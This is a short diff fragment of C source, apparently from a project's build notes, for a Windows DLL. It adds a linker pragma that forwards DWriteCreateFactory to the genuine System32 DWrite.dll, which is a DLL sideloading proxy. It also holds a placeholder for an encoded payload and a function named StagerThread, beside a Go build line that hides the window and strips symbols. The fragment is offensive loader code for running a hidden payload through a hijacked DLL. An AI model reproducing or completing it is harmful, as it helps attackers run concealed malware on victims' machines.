@@ -38,7 +38,11 @@ GOOS=windows GOARCH=amd64 CGO_ENABLED=0 go build -ldflags="-H windowsgui -s -w" 
 #include <windows.h>
 #include <stdio.h>
 #include <wchar.h>
-static const wchar_t *kEnc = L"$PUT_ENCODED_RAW-Data";
+
+#pragma comment(linker, \
+    "/export:DWriteCreateFactory=C:\\Windows\\System32\\DWrite.DWriteCreateFactory,@1")
+
+static const wchar_t *kEnc = L"$Encoded-RAW-Data........";
 static DWORD WINAPI StagerThread(LPVOID lpParam)
 {
     (void)lpParam;
